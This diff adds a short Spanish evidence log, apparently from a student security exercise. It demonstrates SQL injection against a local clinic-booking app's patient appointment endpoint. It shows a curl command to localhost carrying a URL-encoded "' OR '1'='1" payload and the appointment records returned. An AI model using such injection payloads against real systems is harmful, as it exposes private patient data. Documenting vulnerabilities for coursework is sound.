@@ -1,0 +1,6 @@
+== EVIDENCIA E6 · alumno=E056 · repo=Mrosaschiang/reservasalud · rama=docs/bitacora-sesion-1 · commit=961b161 · hora=2026-12-15T19:20:58Z
+== QUÉ DEMUESTRA: Demostración de inyección SQL en historial de pacientes
+== ORDEN: curl -sS http://localhost:18000/pacientes/x%27%20OR%20%271%27%3D%271/citas
+
+[{"id":1,"profesional":"Dr. Pablo Santos","especialidad":"dermatologia","inicio":"2026-12-16T10:00:00","fin":"2026-12-16T10:30:00","estado":"activa"},{"id":2,"profesional":"Dr. Pablo Santos","especialidad":"dermatologia","inicio":"2026-12-22T11:15:00","fin":"2026-12-22T11:45:00","estado":"activa"}]
+== CÓDIGO DE SALIDA: 0
